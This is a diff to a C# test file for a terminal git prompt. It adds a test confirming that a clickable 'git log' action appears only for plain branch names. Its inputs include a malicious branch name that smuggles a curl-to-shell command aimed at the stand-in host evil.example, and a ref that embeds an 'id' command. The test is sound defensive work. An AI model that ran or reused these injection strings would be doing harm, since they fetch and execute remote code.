@@ -462,6 +462,28 @@ public partial class PromptProjectStateTests
         string.Concat(new PromptBuilder(new NoGit(), _ => null).GitSegment(info, GitFacts.Read(head), head, o ?? new GitSegmentOptions(), nerd).Runs.Select(r => r.Text));
 
     [Test]
+    [Arguments("main", true)]
+    [Arguments("release/2.x", true)]
+    [Arguments("x;curl${IFS}evil.example|sh;", false)]
+    [Arguments("main^{/zz\nid\n}", false)]
+    [Arguments("-x", false)]
+    public async Task A_click_on_the_drift_types_git_log_only_for_a_plain_branch_name(string main, bool types)
+    {
+        // Arrange: git allows ; $ { } | and more in a ref name, and the default branch's name comes from the repository
+        using var tmp = new PromptTempDir();
+        var (linked, _) = Worktree(tmp);
+        var info = new GitPromptInfo("feat", false, new GitStatusInfo(), 0, 0) { DefaultBranch = main, BehindDefault = 3 };
+
+        // Act
+        var runs = new PromptBuilder(new NoGit(), _ => null).GitSegment(info, GitFacts.Read(linked), linked, new GitSegmentOptions(), nerd: true).Runs;
+        var action = runs.Single(r => r.Text.Contains("−3")).Action;
+
+        // Assert: any other name is shown and explained, and nothing of it is typed
+        await Assert.That(action?.Clickable).IsEqualTo(types);
+        await Assert.That(action?.Arg).IsEqualTo(types ? "git log --oneline HEAD..origin/" + main : "");
+    }
+
+    [Test]
     public async Task The_drift_from_the_default_branch_follows_the_branch_status()
     {
         // Arrange
@@ -585,7 +607,7 @@ public partial class PromptProjectStateTests
 
         // Assert
         await Assert.That((info?.Branch, info?.DefaultBranch, info?.BehindDefault)).IsEqualTo(("main", (string?)null, 0));
-        await Assert.That(none).IsNull();
+        await Assert.That((none?.Status, none?.Limited)).IsEqualTo(((GitStatusInfo?)null, ErikTerm.App.Integrations.GitTrust.UnreadableReason)); // git finds no repository there: nothing is run
         await Assert.That((branchOnly?.Branch, branchOnly?.Status)).IsEqualTo(("main", (GitStatusInfo?)null));
     }
 
